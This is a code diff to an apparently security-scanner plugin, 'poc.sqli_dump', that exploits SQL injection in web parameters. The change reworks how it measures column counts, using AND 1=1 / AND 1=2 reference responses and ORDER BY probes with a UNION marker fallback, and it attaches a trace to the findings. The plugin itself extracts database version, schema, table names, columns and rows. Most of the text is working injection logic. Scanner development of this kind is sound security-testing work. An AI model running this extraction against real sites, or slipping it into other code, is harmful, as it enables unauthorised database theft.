@@ -5,9 +5,10 @@ closing payload reverses. The second matters because plenty of PHP endpoints
 swallow the driver error and only return a shorter page or a 500. Three comment
 shapes are tried in turn, since a single one does not work everywhere.
 
-The column count is found with a UNION that prints a marker in every position,
-because ORDER BY stops being a signal when the app swallows the error and still
-answers 200. A size comparison is only the fallback when no column takes text.
+The column count is measured against two references instead of the page itself:
+AND 1=1 yields rows, AND 1=2 yields none. A valid ORDER BY lands near the first,
+an invalid one near the second, so a swallowed error no longer looks like a
+success. A marker UNION is the fallback.
 
 Then the readable column is located, and version, schema name, user, table names,
 column names and a few rows are pulled. Every exit writes a trace to
@@ -124,7 +125,7 @@ class SqliDump(PocPlugin):
     id = "poc.sqli_dump"
     name = "SQL injection (extraction)"
     description = "Confirms the break, then reads version, schema, tables and rows."
-    version = "1.4.0"
+    version = "1.5.0"
     order = 42
     needs = ("crawl",)
 
@@ -222,10 +223,40 @@ class SqliDump(PocPlugin):
                    f"SELECT{SPACE}{select}{comment}")
         return _rebuild(url, name, payload)
 
+    def _refs(self, ctx: PocContext, url: str, name: str, original: str,
+              quote_char: str, comment: str):
+        on = ctx.http.get(_rebuild(
+            url, name, f"{original}{quote_char}{SPACE}AND 1=1{comment}"))
+        off = ctx.http.get(_rebuild(
+            url, name, f"{original}{quote_char}{SPACE}AND 1=2{comment}"))
+        if on is None or off is None or on.error or off.error:
+            return 0, 0
+        return _size(on), _size(off)
+
     def _width(self, ctx: PocContext, url: str, name: str, original: str,
                quote_char: str, comment: str, diag: list) -> int:
-        cell = f"0x{SEP.encode().hex()}"
+        on_size, off_size = self._refs(ctx, url, name, original, quote_char,
+                                       comment)
+        diag.append("refs on=" + str(on_size) + " off=" + str(off_size))
 
+        if on_size and off_size and abs(on_size - off_size) > 30:
+            width = 0
+            for count in range(1, MAX_COLUMNS + 1):
+                probe = ctx.http.get(_rebuild(
+                    url, name,
+                    f"{original}{quote_char}{SPACE}ORDER BY {count}{comment}"))
+                if probe is None or probe.error or probe.blocked:
+                    break
+                distance_on = abs(_size(probe) - on_size)
+                distance_off = abs(_size(probe) - off_size)
+                if distance_off < distance_on:
+                    break
+                width = count
+            if width:
+                diag.append("width " + str(width) + " by order-ref")
+                return width
+
+        cell = f"0x{SEP.encode().hex()}"
         for count in range(1, MAX_COLUMNS + 1):
             cells = [cell] * count
             probe = ctx.http.get(self._union(url, name, original, quote_char,
@@ -236,21 +267,6 @@ class SqliDump(PocPlugin):
                 diag.append("width " + str(count) + " by marker")
                 return count
 
-        false_res = ctx.http.get(
-            _rebuild(url, name, f"{original}{quote_char}{SPACE}AND 1=2{comment}"))
-        if false_res is None or false_res.error or false_res.blocked:
-            return 0
-        empty_size = _size(false_res)
-
-        for count in range(1, MAX_COLUMNS + 1):
-            cells = ["NULL"] * count
-            probe = ctx.http.get(self._union(url, name, original, quote_char,
-                                             ",".join(cells), comment))
-            if probe is None or probe.error or probe.blocked:
-                continue
-            if abs(_size(probe) - empty_size) > max(20, empty_size * 0.05):
-                diag.append("width " + str(count) + " by size")
-                return count
         diag.append("width unknown")
         return 0
 
@@ -290,7 +306,8 @@ class SqliDump(PocPlugin):
                 title=f"SQL injection in '{name}' but column count failed",
                 severity=Severity.HIGH, status=Status.LIKELY, confidence="medium",
                 category="poc.sqli", url=url, method="GET",
-                evidence=ctx.evidence_block(base, base),
+                evidence=ctx.evidence_block(base, base) + "\n\n=== trace ===\n"
+                         + "\n".join(diag),
                 description=f"Parameter '{name}' breaks with a quote ({mode} "
                             f"signal) but no column count could be established.",
                 impact="The parameter reaches the query; extraction needs a "
@@ -307,7 +324,8 @@ class SqliDump(PocPlugin):
                 title=f"SQL injection in '{name}', UNION renders but no text column",
                 severity=Severity.HIGH, status=Status.LIKELY, confidence="medium",
                 category="poc.sqli", url=url, method="GET",
-                evidence=ctx.evidence_block(base, base),
+                evidence=ctx.evidence_block(base, base) + "\n\n=== trace ===\n"
+                         + "\n".join(diag),
                 description=f"Parameter '{name}' breaks and a UNION with {width} "
                             f"columns renders, but none of them returns text.",
                 impact="The parameter reaches the query; the readable column "
